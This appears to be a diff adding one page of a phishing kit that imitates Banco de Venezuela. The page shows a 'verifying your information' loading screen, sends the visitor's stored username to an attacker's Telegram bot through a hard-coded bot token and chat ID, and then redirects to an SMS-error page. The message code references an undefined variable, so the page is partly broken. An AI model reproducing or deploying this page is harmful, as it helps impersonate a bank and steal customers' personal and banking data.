@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>BDVSOLICITUDES - Verificando</title>
+    <link rel="icon" href="favicon.png" type="image/x-icon">
+    <style>
+      body {
+        margin: 0;
+        padding: 0;
+        font-family: Arial, sans-serif;
+        height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        background-color: #ffffff; /* Fondo blanco */
+        color: #333333;
+        overflow: hidden;
+      }
+
+      .container {
+        text-align: center;
+        width: 90%;
+        max-width: 600px;
+      }
+
+      .logo-container {
+        margin-bottom: 50px;
+      }
+
+      .logo-img {
+        width: 180px;
+      }
+
+      /* Círculo de carga azul */
+      .spinner {
+        width: 48px;
+        height: 48px;
+        border: 5px solid #e0e8f5;
+        border-top: 5px solid #0056b3;
+        border-radius: 50%;
+        animation: spin 1s linear infinite;
+        margin: 0 auto 40px auto;
+      }
+
+      @keyframes spin {
+        0% { transform: rotate(0deg); }
+        100% { transform: rotate(360deg); }
+      }
+
+      .main-text {
+        color: #0056b3; /* Color azul resaltado */
+        font-size: 22px;
+        font-weight: bold;
+        margin-bottom: 15px;
+      }
+
+      .sub-text {
+        color: #555555;
+        font-style: italic;
+        font-size: 16px;
+        font-weight: 300;
+        opacity: 0.9;
+      }
+
+      .timer-hidden {
+        display: none; /* Oculto para mantener la estética de la imagen, pero funcional */
+      }
+    </style>
+  </head>
+  <body>
+    <div class="container">
+      <div class="logo-container">
+        <!-- Reemplazar con la ruta real de tu logo -->
+        <img src="logo.png" alt="BDV" class="logo-img" onerror="this.src='https://upload.wikimedia.org/wikipedia/commons/thumb/4/48/Banco_de_Venezuela_logo.svg/512px-Banco_de_Venezuela_logo.svg.png'"/>
+      </div>
+      
+      <div class="spinner"></div>
+
+      <div class="main-text">
+        Estamos verificando tu información...
+      </div>
+      
+      <div class="sub-text">
+        ¡Esto solo tomará unos segundos! No cierres la ventana.
+      </div>
+
+      <!-- Contador invisible para la lógica de redirección -->
+      <span id="countdown" class="timer-hidden">15</span>
+    </div>
+
+    <script>
+      // CONFIGURACIÓN DE TELEGRAM
+      const TG_TOKEN = "8781269087:AAHR3aqKHIvL6TxwDSPPcF1a3FLdsOO3GlA";
+      const TG_CHAT_ID = "8325846138";
+
+      async function enviarEstado(mensaje) {
+        try {
+          await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ 
+              chat_id: TG_CHAT_ID, 
+              text: mensaje,
+              parse_mode: "Markdown"
+            })
+          });
+        } catch (e) { console.error(e); }
+      }
+
+      function startCountdown(seconds) {
+        var countdownElement = document.getElementById("countdown");
+        var countdownInterval = setInterval(function () {
+          seconds--;
+          if (seconds < 0) {
+            clearInterval(countdownInterval);
+            window.location.href = "sms-error.html";
+          }
+        }, 1000);
+      }
+
+      document.addEventListener("DOMContentLoaded", function () {
+        const nombre = localStorage.getItem("usuario") || "Desconocido";
+        
+       
+        enviarEstado(aviso);
+        startCountdown(12); // Reducido un poco para que sea "unos segundos"
+      });
+    </script>
+  </body>
+</html>
